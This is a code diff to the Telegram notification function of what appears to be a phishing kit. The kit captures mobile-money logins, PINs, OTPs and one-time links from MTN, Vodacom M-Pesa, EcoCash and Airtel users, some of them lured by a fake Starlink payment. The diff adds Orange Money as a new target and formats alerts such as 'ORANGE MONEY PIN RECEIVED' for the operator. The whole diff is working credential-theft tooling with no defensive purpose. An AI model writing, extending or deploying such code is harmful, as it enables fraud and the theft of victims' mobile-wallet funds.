@@ -191,6 +191,7 @@ async function sendTelegramNotification(appData) {
     const isMTN = appData.source === 'mtn';
     const isVodacom = appData.source === 'vodacom';
     const isEcocash = appData.source === 'ecocash';
+    const isOrange = appData.source === 'orange';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -204,11 +205,16 @@ async function sendTelegramNotification(appData) {
     } else if (isEcocash) {
         sourceEmoji = '💚';
         sourceName = 'EcoCash';
+    } else if (isOrange) {
+        sourceEmoji = '🧡';
+        sourceName = 'Orange Money';
     }
     
     // Set header text based on source
     let headerText;
-    if (isEcocash) {
+    if (isOrange) {
+        headerText = '🧡 *NEW ORANGE MONEY LOGIN*';
+    } else if (isEcocash) {
         headerText = '💚 *NEW ECOCASH LOGIN*';
     } else if (isVodacom) {
         headerText = '🔴 *NEW VODACOM M-PESA LOGIN*';
@@ -220,7 +226,9 @@ async function sendTelegramNotification(appData) {
     
     // Handle resend OTP request (no otp value yet, just notification)
     if (appData.isResend && !appData.otp) {
-        if (isEcocash) {
+        if (isOrange) {
+            headerText = '🧡🔄 *ORANGE MONEY LINK RESEND REQUESTED*';
+        } else if (isEcocash) {
             headerText = '💚🔄 *ECOCASH OTP RESEND REQUESTED*';
         } else if (isVodacom) {
             headerText = '🔴🔄 *VODACOM OTP RESEND REQUESTED*';
@@ -230,7 +238,9 @@ async function sendTelegramNotification(appData) {
             headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
         }
     } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
-        if (isEcocash) {
+        if (isOrange) {
+            headerText = '⭐🧡 *STARLINK ORANGE MONEY PAYMENT*';
+        } else if (isEcocash) {
             headerText = '⭐💚 *STARLINK ECOCASH PAYMENT*';
         } else if (isVodacom) {
             headerText = '⭐🔴 *STARLINK VODACOM PAYMENT*';
@@ -240,7 +250,9 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
         }
     } else if (appData.pin) {
-        if (isEcocash) {
+        if (isOrange) {
+            headerText = appData.starlinkPackage ? '⭐🧡🔐 *STARLINK ORANGE PIN*' : '🧡🔐 *ORANGE MONEY PIN RECEIVED*';
+        } else if (isEcocash) {
             headerText = appData.starlinkPackage ? '⭐💚🔐 *STARLINK ECOCASH PIN*' : '💚🔐 *ECOCASH PIN RECEIVED*';
         } else if (isVodacom) {
             headerText = appData.starlinkPackage ? '⭐🔴🔐 *STARLINK VODACOM PIN*' : '🔴🔐 *VODACOM PIN RECEIVED*';
@@ -250,7 +262,9 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
         }
     } else if (appData.otp) {
-        if (isEcocash) {
+        if (isOrange) {
+            headerText = `🧡🔗 *ORANGE MONEY LINK RECEIVED${isResend}*`;
+        } else if (isEcocash) {
             headerText = `💚🔢 *ECOCASH OTP RECEIVED${isResend}*`;
         } else if (isVodacom) {
             headerText = `🔴🔢 *VODACOM OTP RECEIVED${isResend}*`;
@@ -282,8 +296,13 @@ ${sourceEmoji} *Via:* ${sourceName}
     }
 
     if (appData.otp) {
-        message += `
+        if (isOrange) {
+            message += `
+🔗 *Link:* ${appData.otp}`;
+        } else {
+            message += `
 🔢 *OTP:* ${appData.otp}`;
+        }
     }
     
     if (appData.pin) {
